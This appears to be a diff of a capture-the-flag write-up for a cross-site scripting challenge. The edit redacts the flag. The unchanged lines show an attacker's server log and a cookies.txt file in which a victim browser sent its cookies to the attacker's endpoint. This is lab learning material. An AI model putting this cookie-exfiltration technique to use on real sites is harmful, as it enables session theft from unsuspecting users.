@@ -1397,7 +1397,7 @@ Server log after the admin viewed the moderation panel:
 
 ```bash
 [Mon Dec  7 21:14:41 2026] 10.129.234.166:50662 [200]: GET /script.js
-[Mon Dec  7 21:14:41 2026] 10.129.234.166:50664 [200]: GET /index.php?c=wordpress_test_cookie=WP%20Cookie%20check; wp-settings-time-2=1796696081; flag=HTB{cr055_5173_5cr1p71n6_n1nj4}
+[Mon Dec  7 21:14:41 2026] 10.129.234.166:50664 [200]: GET /index.php?c=wordpress_test_cookie=WP%20Cookie%20check; wp-settings-time-2=1796696081; flag=HTB{...}
 ```
 
 `cookies.txt`:
@@ -1405,10 +1405,10 @@ Server log after the admin viewed the moderation panel:
 ```bash
 Victim IP: 10.129.234.166 | Cookie: wordpress_test_cookie=WP Cookie check
 Victim IP: 10.129.234.166 | Cookie:  wp-settings-time-2=1796696081
-Victim IP: 10.129.234.166 | Cookie:  flag=HTB{cr055_5173_5cr1p71n6_n1nj4}
+Victim IP: 10.129.234.166 | Cookie:  flag=HTB{...}
 ```
 
-**Flag:** `HTB{cr055_5173_5cr1p71n6_n1nj4}`
+**Flag:** `HTB{...}`
 
 </details>
 
